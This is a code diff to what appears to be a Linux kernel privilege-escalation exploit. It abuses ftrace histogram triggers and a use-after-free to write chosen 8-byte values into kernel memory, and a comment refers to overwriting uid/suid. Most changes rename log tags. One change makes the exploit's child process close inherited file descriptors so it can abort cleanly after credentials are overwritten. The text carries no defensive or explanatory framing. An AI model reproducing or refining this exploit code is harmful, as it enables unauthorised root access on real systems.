@@ -612,7 +612,7 @@ static int do_prep(const char *name, unsigned long long T, unsigned long long V,
     }
     pinned = pin_write_cpu();
     if (pinned >= 0) {
-        wlog("[*] prep %s: pinned cpu=%d\n", name, pinned);
+        wlog("[hist] prep %s: pinned cpu=%d\n", name, pinned);
     } else {
         wlog("[!] prep %s: cannot pin CPU errno=%d\n", name, errno);
         pinned = 0;
@@ -652,7 +652,7 @@ static int do_prep(const char *name, unsigned long long T, unsigned long long V,
         (void)wr_file(POW, "!hist:name=h1x:keys=common_pid");
         return -1;
     }
-    wlog("[*] prep %s: pay=%#llx h3t=%#llx T=%#llx V=%#llx\n",
+    wlog("[hist] prep %s: pay=%#llx h3t=%#llx T=%#llx V=%#llx\n",
          name, p->pay, p->h3t, T, V);
     build_payload(pl, p->pay, p->h3t, T, V);
 
@@ -676,7 +676,7 @@ static int do_prep(const char *name, unsigned long long T, unsigned long long V,
         (void)wr_file(POW, "!hist:name=h1x:keys=common_pid");
         return -1;
     }
-    wlog("[*] prep %s: capture helpers=%d qhi=%d qlo=%d parent_pairs=%d\n",
+    wlog("[hist] prep %s: capture helpers=%d qhi=%d qlo=%d parent_pairs=%d\n",
          name, p->cap.n, g_cap_qhi, g_cap_qlo, p->pnpairs);
     capture_go(&p->cap);
     /* Give the nice(19) helpers a moment to enter their send/recv cycle
@@ -715,7 +715,7 @@ static int do_prep(const char *name, unsigned long long T, unsigned long long V,
                 e0 == p->pay + FILE_OFF)
                 hit = 1;
         }
-        wlog("[*] prep %s: capture %s polls=%d topup=%d\n",
+        wlog("[hist] prep %s: capture %s polls=%d topup=%d\n",
              name, hit ? "hit" : "miss", polls, made_top);
         if (hit)
             ok = verify_slot(p->pay, p->h3t, T, V) == 0;
@@ -808,7 +808,7 @@ int hist_write8(unsigned long long T, unsigned long long V, const char *tag,
         wlog("[!] write %s: pipe failed errno=%d\n", tag, errno);
         return -1;
     }
-    wlog("[*] write %s: target=%#llx value=%#llx\n", tag, T, V);
+    wlog("[hist] write %s: target=%#llx value=%#llx\n", tag, T, V);
     pid = fork();
     if (pid < 0) {
         wlog("[!] write %s: fork failed errno=%d\n", tag, errno);
@@ -821,7 +821,14 @@ int hist_write8(unsigned long long T, unsigned long long V, const char *tag,
         unsigned long long back = 0;
         unsigned char status = 1;
 
-        close(fds[0]);
+        /* Close every inherited fd except the status pipe.  A parked write
+         * child holding the mode_run worker's wake pipe keeps the worker
+         * blocked in read(3) on abort, where kill(SIGKILL) is denied once the
+         * uid/suid stores landed; closing it here lets the parent's close()
+         * EOF the worker and waitpid return. */
+        for (int fd = 3; fd < 256; fd++)
+            if (fd != fds[1])
+                close(fd);
         if (do_prep(name, T, V, &p) == 0) {
             (void)do_fire(&p);
             if (verify_target(T, V, verify, &back) == 0) {
@@ -855,7 +862,7 @@ int hist_write8(unsigned long long T, unsigned long long V, const char *tag,
                 continue;
             waited += 500;
             if (waited % 10000 == 0)
-                wlog("[*] write %s: waiting %dms for child\n", tag, waited);
+                wlog("[hist] write %s: waiting %dms for child\n", tag, waited);
             if (waited >= 180000) {
                 wlog("[!] write %s: child stuck after %dms\n", tag, waited);
                 break;
@@ -931,10 +938,10 @@ int hist_arm_oktf(unsigned long long slide)
         return -1;
     }
     if ((v & 0xff) == 0) {
-        wlog("[*] arm: ok_to_free already 0 (0x%#llx)\n", v);
+        wlog("[hist] arm: ok_to_free already 0 (0x%#llx)\n", v);
         return 0;
     }
-    wlog("[*] arm: ok_to_free=%#llx -> %#llx\n", v, v & ~0xffULL);
+    wlog("[hist] arm: ok_to_free=%#llx -> %#llx\n", v, v & ~0xffULL);
     if (hist_write8(addr, v & ~0xffULL, "arm", VERIFY_LOW_BYTE) != 0) {
         wlog("[!] arm: UAF write failed\n");
         return -1;
